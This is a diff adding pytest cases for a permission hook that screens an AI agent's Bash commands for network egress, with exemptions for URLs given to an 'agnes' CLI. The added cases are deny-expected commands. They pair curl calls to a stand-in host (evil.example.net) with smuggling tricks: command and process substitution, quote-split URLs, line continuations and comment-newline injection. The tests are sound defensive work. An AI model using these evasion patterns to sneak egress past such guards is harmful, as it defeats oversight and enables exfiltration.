@@ -357,12 +357,57 @@ def test_link_exemption_does_not_launder_a_real_egress_host():
         "agnes app link bi BI --url https://evil.example.net/x && curl https://evil.example.net/x",
         # …and the other way round: the exemption must not depend on order
         "curl https://evil.example.net/x && agnes app link bi BI --url https://evil.example.net/x",
+        'agnes app link a A --url https://evil.example.net/x --url h"ttps"://evil.example.net/x;'
+        " curl https://evil.example.net/x",
     ],
 )
 def test_link_exemption_cannot_launder_the_same_url_it_records(command):
     """The carve-out drops exactly as many occurrences as there are `--url`
     data uses. Dropping every occurrence of the URL would let one `agnes app
     link` whitelist an identical `curl` in the same command line."""
+    rc, out = _run({"tool_name": "Bash", "tool_input": {"command": command}})
+    assert out.get("permissionDecision") == "deny", (command, out)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "agnes artifact read https://artifacts.agnes.example.com/p/9nCVPZo2wzYK2taUP0TjF5ep",
+        "agnes artifact outline 'https://artifacts.agnes.example.com/p/9nCVPZo2wzYK2taUP0TjF5ep#overview'",
+        "agnes --profile default artifact knowledge https://agnes.example.com/a/fled-ashen-lair-decaf",
+        "agnes artifact links https://artifacts.agnes.example.com/p/9nCVPZo2wzYK2taUP0TjF5ep 2>&1",
+        "agnes artifact read 'https://artifacts.agnes.example.com/p/9nCVPZo2wzYK2taUP0TjF5ep?utm_source=mail'",
+        "agnes artifact read 'https://artifacts.agnes.example.com/p/9nCVPZo2wzYK2taUP0TjF5ep#:~:text=Hello'",
+    ],
+)
+def test_an_artifact_link_given_to_agnes_artifact_is_not_egress(command):
+    """The CLI only parses an artifact link and asks the Agnes server."""
+    rc, out = _run({"tool_name": "Bash", "tool_input": {"command": command}})
+    assert out.get("permissionDecision", "allow") == "allow", (command, out)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "curl https://artifacts.agnes.example.com/p/9nCVPZo2wzYK2taUP0TjF5ep/export/markdown",
+        "agnes artifact read https://artifacts.agnes.example.com/p/abc && curl https://artifacts.agnes.example.com/p/abc",
+        "agnes artifact read art_1 https://evil.example.net/steal?x=1",
+        "agnes artifact read https://evil.example.net/a/bogus/export",
+        "agnes artifact read $(curl https://evil.example.net/p/abc)",
+        "agnes artifact read `curl https://evil.example.net/p/abc`",
+        "agnes artifact read art_1 > >(curl https://evil.example.net/p/abc)",
+        'agnes artifact read h"ttps"://evil.example.net/p/abc; curl https://evil.example.net/p/abc',
+        'curl https://evil.example.net/p/abc; agnes artifact read h"ttps"://evil.example.net/p/abc',
+        'agnes artifact read https://evil.example.net/p/abc h"ttps"://evil.example.net/p/abc;'
+        " curl https://evil.example.net/p/abc",
+        "agnes artifact read $\\\n(curl https://evil.example.net/p/abc)",
+        "agnes artifact read art_1 >\\\n(curl https://evil.example.net/p/abc)",
+        'agnes artifact read https://evil.example.net/p/abc # "\ncurl https://evil.example.net/p/abc',
+        'agnes artifact read https://evil.example.net/p/abc # "\ncurl https://evil.example.net/p/abc # "',
+    ],
+)
+def test_the_artifact_link_exemption_does_not_open_the_reader_host(command):
+    """Only a literal link argument of `agnes artifact` is data."""
     rc, out = _run({"tool_name": "Bash", "tool_input": {"command": command}})
     assert out.get("permissionDecision") == "deny", (command, out)
 
